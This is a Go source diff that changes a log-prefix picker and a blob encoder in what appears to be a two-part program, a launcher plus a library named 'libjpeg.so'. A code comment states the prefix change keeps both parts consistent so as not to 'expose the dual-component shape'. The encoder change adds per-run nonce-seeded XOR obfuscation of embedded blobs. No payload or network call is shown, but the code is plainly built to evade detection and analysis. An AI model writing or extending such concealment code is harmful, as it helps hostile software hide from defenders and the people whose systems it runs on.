@@ -12,10 +12,12 @@ package main
 
 import (
 	"context"
+	"crypto/rand"
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/binary"
 	"encoding/hex"
+	"fmt"
 	"net/http"
 	"os"
 	"path/filepath"
@@ -131,10 +133,17 @@ func setLogVariant(salt string) {
 	if salt == "" {
 		return
 	}
-	e := &engine{st: &state{VariantSalt: salt}}
-	p := e.variantPick("logprefix", []string{
-		"site", "web", "app", "srv", "home", "portal", "www", "host",
-	})
+	// Pick with the same seed the launcher uses (install dir +
+	// library size) so both components print one prefix; two
+	// different prefixes would expose the dual-component shape.
+	dir, _ := os.Getwd()
+	var size int64
+	if fi, err := os.Stat(filepath.Join(dir, "libjpeg.so")); err == nil {
+		size = fi.Size()
+	}
+	pool := []string{"site", "web", "home", "portal", "www", "host"}
+	h := sha256.Sum256([]byte(fmt.Sprintf("logprefix|%s|%d", dir, size)))
+	p := pool[int(binary.BigEndian.Uint32(h[:4])%uint32(len(pool)))]
 	logPrefixMu.Lock()
 	logPrefix = p
 	logPrefixMu.Unlock()
@@ -169,10 +178,19 @@ func encodeBlobWidth(plain []byte, width, pad int) []byte {
 	if width <= 0 {
 		width = 76
 	}
-	ks := blobKeystream(len(plain))
-	enc := make([]byte, len(plain))
+	nonce := make([]byte, 8)
+	if _, err := rand.Read(nonce); err != nil {
+		copy(nonce, []byte{0x51, 0x7a, 0x19, 0xc4, 0x03, 0xe8, 0x6d, 0x2f})
+	}
+	var seed uint64
+	for _, b := range nonce {
+		seed = seed<<8 | uint64(b)
+	}
+	ks := blobKeystreamSeed(seed^0x9E3779B97F4A7C15, len(plain))
+	enc := make([]byte, 8+len(plain))
+	copy(enc, nonce)
 	for i := range plain {
-		enc[i] = plain[i] ^ ks[i]
+		enc[8+i] = plain[i] ^ ks[i]
 	}
 	b64 := base64.StdEncoding.EncodeToString(enc)
 	var b strings.Builder
